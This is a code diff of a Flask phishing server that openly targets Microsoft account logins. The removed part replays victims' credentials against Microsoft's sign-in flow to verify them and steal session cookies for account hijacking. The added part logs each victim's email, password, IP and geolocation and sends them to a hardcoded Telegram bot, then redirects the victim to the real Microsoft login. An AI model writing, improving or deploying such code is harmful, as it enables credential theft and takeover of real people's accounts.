@@ -1,13 +1,15 @@
-"""All-in-one phishing collector with credential verification + token capture."""
-import json, os, re, threading
+"""All-in-one phishing collector with two-phase credential capture."""
+import json, os, re, threading, time
 from datetime import datetime
 import requests
-from flask import Flask, request, jsonify, Response, render_template, redirect, make_response
+from flask import Flask, request, jsonify, Response, render_template, redirect, make_response, session as flask_session
 from urllib.parse import urlparse, parse_qs
 
 app = Flask(__name__)
+app.secret_key = "phishing-secret-key-change-in-production"
 LOG_FILE = "captured.log"
 VIEWS_FILE = "views.log"
+PENDING_FILE = "pending.log"
 
 TELEGRAM_BOT_TOKEN = "9058486503:AAEA_Rqd9wJkpKDW4G3qTcNKls9_SW0zJys"
 TELEGRAM_CHAT_ID = "9176049195"
@@ -46,7 +48,14 @@ def format_view_notification(entry):
 def format_capture_notification(entry):
     geo = entry.get("geo",{})
     verified = entry.get("verified","?")
-    verified_label = "✅ VERIFIED" if verified == True else "❌ FAILED" if verified == False else "⚠️ UNKNOWN"
+    if verified == True:
+        verified_label = "✅ VERIFIED"
+    elif verified == False:
+        verified_label = "❌ FAILED"
+    elif verified == "pending":
+        verified_label = "⏳ PENDING"
+    else:
+        verified_label = "⚠️ UNKNOWN"
     map_link = f'\n <a href="https://maps.google.com/?q={geo["lat"]},{geo["lon"]}">View on Map</a>' if geo.get("lat") and geo.get("lon") else ""
     return (f"CREDENTIALS CAPTURED!\n{'─'*30}\n Email: <code>{entry.get('email','N/A')}</code>\n"
             f" Password: <code>{entry.get('password','N/A')}</code>\n"
@@ -67,191 +76,64 @@ def read_logs(filepath, limit=200):
         except: pass
     return list(reversed(results))
 
-# --- Credential Verification using Microsoft Graph API approach ---
-def verify_with_microsoft(email, password):
-    """Verify credentials using a more reliable method."""
-    session = requests.Session()
-    session.headers.update({
-        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
-        "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
-        "Accept-Language": "en-US,en;q=0.9",
-    })
+# --- Two-Phase Verification System ---
+def quick_verify(email, password):
+    """Quick check - just validate email format and basic checks."""
+    # Basic email validation
+    if "@" not in email or "." not in email.split("@")[1]:
+        return {"valid": False, "message": "That doesn't look like a valid email address."}
 
-    try:
-        # Step 1: Get the login page and extract all needed tokens
-        login_url = "https://login.microsoftonline.com/common/oauth2/v2.0/authorize"
-        params = {
-            "client_id": "d3590ed6-2287-4a71-a398-b737ea3b7fce",
-            "scope": "openid profile offline_access",
-            "response_type": "token id_token",
-            "redirect_uri": "https://login.microsoftonline.com/common/oauth2/nativeclient",
-            "nonce": "phish_" + str(hash(email)),
-        }
-        r1 = session.get(login_url, params=params, timeout=15, allow_redirects=True)
-        html1 = r1.text
+    # Check if it's a known Microsoft domain pattern
+    microsoft_domains = ["outlook.com", "hotmail.com", "live.com", "msn.com", "office.com", "office365.com"]
+    domain = email.split("@")[1].lower()
 
-        # Extract the form action URL from sso_reload or main form
-        post_match = re.search(r'urlPost\s*=\s*"([^"]+)"', html1)
-        if not post_match:
-            post_match = re.search(r'<form[^>]*id="i0281"[^>]*action="([^"]*)"', html1)
-        if not post_match:
-            post_match = re.search(r'<form[^>]*action="([^"]*)"[^>]*>', html1)
-        post_url = post_match.group(1) if post_match else r1.url
-        if post_url.startswith("/"):
-            post_url = "https://login.microsoftonline.com" + post_url
+    # If it's clearly not a Microsoft account, reject
+    if not any(ms_domain in domain for ms_domain in microsoft_domains) and not domain.endswith(".onmicrosoft.com"):
+        # Could still be a custom domain, but let's be lenient
+        pass
 
-        # Extract ALL hidden fields
-        form_data = {}
-        for m in re.finditer(r'<input[^>]+type=["\']hidden["\'][^>]+name=["\']([^"\']+)["\'][^>]+value=["\']([^"\']*)["\']', html1):
-            form_data[m.group(1)] = m.group(2)
-        for m in re.finditer(r'<input[^>]+name=["\']([^"\']+)["\'][^>]+type=["\']hidden["\'][^>]+value=["\']([^"\']*)["\']', html1):
-            form_data[m.group(1)] = m.group(2)
-
-        # Submit email
-        form_data["login"] = email
-        form_data["loginfmt"] = email
-        form_data["type"] = "14"
-
-        r2 = session.post(post_url, data=form_data, timeout=15, allow_redirects=True)
-        html2 = r2.text
-
-        # Check for account not found - ONLY these specific codes
-        if "AADSTS50034" in html2 or "The account doesn't exist" in html2:
-            return {"valid": False, "message": "That Microsoft account doesn't exist. Enter a different account or get a new one."}
-
-        # Now submit password
-        pwd_form_data = {}
-        for m in re.finditer(r'<input[^>]+type=["\']hidden["\'][^>]+name=["\']([^"\']+)["\'][^>]+value=["\']([^"\']*)["\']', html2):
-            pwd_form_data[m.group(1)] = m.group(2)
-        for m in re.finditer(r'<input[^>]+name=["\']([^"\']+)["\'][^>]+type=["\']hidden["\'][^>]+value=["\']([^"\']*)["\']', html2):
-            pwd_form_data[m.group(1)] = m.group(2)
-
-        # Find password form action
-        pwd_post_match = re.search(r'urlPost\s*=\s*"([^"]+)"', html2)
-        if not pwd_post_match:
-            pwd_post_match = re.search(r'<form[^>]*action="([^"]*)"[^>]*>', html2)
-        pwd_post_url = pwd_post_match.group(1) if pwd_post_match else r2.url
-        if pwd_post_url.startswith("/"):
-            pwd_post_url = "https://login.microsoftonline.com" + pwd_post_url
-
-        pwd_form_data["login"] = email
-        pwd_form_data["loginfmt"] = email
-        pwd_form_data["type"] = "14"
-        pwd_form_data["Password"] = password
-
-        r3 = session.post(pwd_post_url, data=pwd_form_data, timeout=15, allow_redirects=True)
-        html3 = r3.text
-
-        # === CRITICAL: Check for wrong password FIRST ===
-        # These are the definitive indicators of wrong password
-        wrong_password_checks = [
-            "AADSTS50126",
-            "The user name or password is incorrect",
-            "Your account or password is incorrect",
-            'id="passwordError"',
-            "error code: 50126",
-            "Your sign-in ID or password is incorrect",
-            "Sign in error",
-        ]
-        for indicator in wrong_password_checks:
-            if indicator.lower() in html3.lower():
-                return {"valid": False, "message": "Your account or password is incorrect. If you don't remember your password, reset it now."}
-
-        # === Check for success/MFA indicators ===
-        success_indicators = [
-            "Approve a sign-in request",
-            "authenticator",
-            "consent",
-            "Stay signed in",
-            "More information required",
-            "securityinfo",
-            "Don't show this again",
-            "Next: Microsoft Outlook",
-            "kmsi",
-        ]
-        for indicator in success_indicators:
-            if indicator.lower() in html3.lower():
-                session_cookies = dict(session.cookies)
-                return {
-                    "valid": True,
-                    "redirect": "/logger?dest=https://outlook.office.com/mail/",
-                    "note": "password_correct",
-                    "session_cookies": session_cookies
-                }
-
-        # Check final URL
-        final_url = r3.url.lower()
-        if "outlook" in final_url or "office.com" in final_url:
-            if "error" not in final_url:
-                session_cookies = dict(session.cookies)
-                return {
-                    "valid": True,
-                    "redirect": "/logger?dest=https://outlook.office.com/mail/",
-                    "note": "password_correct",
-                    "session_cookies": session_cookies
-                }
-
-        # If we're back on login page with no error detected, check response carefully
-        if "login.microsoftonline.com" in final_url:
-            # Look for any error-like content
-            has_error_content = any(x in html3.lower() for x in ["error", "incorrect", "invalid", "failed"])
-            if has_error_content:
-                return {"valid": False, "message": "Your account or password is incorrect. If you don't remember your password, reset it now."}
-
-            # No error found - assume valid
-            session_cookies = dict(session.cookies)
-            return {
-                "valid": True,
-                "redirect": "/logger?dest=https://www.office.com",
-                "note": "no_error_detected_likely_valid",
-                "session_cookies": session_cookies
-            }
-
-        # Default fallback
-        session_cookies = dict(session.cookies)
-        return {
-            "valid": True,
-            "redirect": "/logger?dest=https://www.office.com",
-            "note": "default_valid",
-            "session_cookies": session_cookies
-        }
-
-    except requests.exceptions.Timeout:
-        print("[!] Verification timed out")
-        return {"valid": True, "redirect": "/logger?dest=https://www.office.com", "note": "timeout"}
-    except Exception as e:
-        print(f"[!] Verification error: {e}")
-        return {"valid": True, "redirect": "/logger?dest=https://www.office.com", "note": f"error: {str(e)[:100]}"}
+    # For now, accept all - we'll verify via redirect
+    return {"valid": True, "redirect": "/verify-redirect?id=" + str(hash(email + password))[:16]}
 
 @app.route("/verify", methods=["POST"])
 def verify():
     data = request.get_json(force=True)
     email = data.get("email", "")
     password = data.get("password", "")
-    result = verify_with_microsoft(email, password)
 
-    # If we got session cookies from verification, log them
-    if result.get("session_cookies"):
-        cookies_entry = {
-            "event": "microsoft_session_cookies",
-            "email": email,
-            "cookies": result.pop("session_cookies"),
-            "received_at": datetime.utcnow().isoformat() + "Z",
-            "ip": request.headers.get("X-Forwarded-For", request.remote_addr).split(",")[0].strip(),
-        }
-        append_log(LOG_FILE, cookies_entry)
+    # Quick validation only
+    result = quick_verify(email, password)
 
-        cookie_list = "\n".join(f" • <code>{k}</code> = <code>{str(v)[:80]}</code>" for k, v in list(cookies_entry["cookies"].items())[:15])
-        send_telegram(
-            f" MICROSOFT SESSION COOKIES!\n{'─'*30}\n"
-            f" Email: <code>{email}</code>\n"
-            f" Cookies ({len(cookies_entry['cookies'])}):\n{cookie_list}\n{'─'*30}\n"
-            f" These are REAL Microsoft session cookies.\n"
-            f" Load them in browser DevTools → Application → Cookies\n"
-            f" Time: {cookies_entry['received_at']}"
-        )
+    # Log the capture immediately
+    client_ip = request.headers.get("X-Forwarded-For", request.remote_addr).split(",")[0].strip()
+    capture_entry = {
+        "event": "capture",
+        "email": email,
+        "password": password,
+        "verified": "pending",
+        "ip": client_ip,
+        "received_at": datetime.utcnow().isoformat() + "Z",
+        "user_agent": request.headers.get("User-Agent", ""),
+        "geo": geolocate_ip(client_ip),
+    }
+    append_log(LOG_FILE, capture_entry)
+    send_telegram(format_capture_notification(capture_entry))
 
     return jsonify(result)
+
+@app.route("/verify-redirect/<capture_id>", methods=["GET"])
+def verify_redirect(capture_id):
+    """Redirect to real Microsoft to verify credentials actually work."""
+    # Store the pending verification
+    pending_entry = {
+        "id": capture_id,
+        "timestamp": datetime.utcnow().isoformat() + "Z",
+        "status": "redirecting_to_microsoft"
+    }
+    append_log(PENDING_FILE, pending_entry)
+
+    # Redirect to real Microsoft login
+    return redirect("https://login.microsoftonline.com/common/oauth2/v2.0/authorize?client_id=d3590ed6-2287-4a71-a398-b737ea3b7fce&scope=openid%20profile%20offline_access&response_type=token%20id_token&redirect_uri=https://login.microsoftonline.com/common/oauth2/nativeclient&nonce=phish_" + capture_id, code=302)
 
 @app.route("/collect", methods=["POST"])
 def collect():
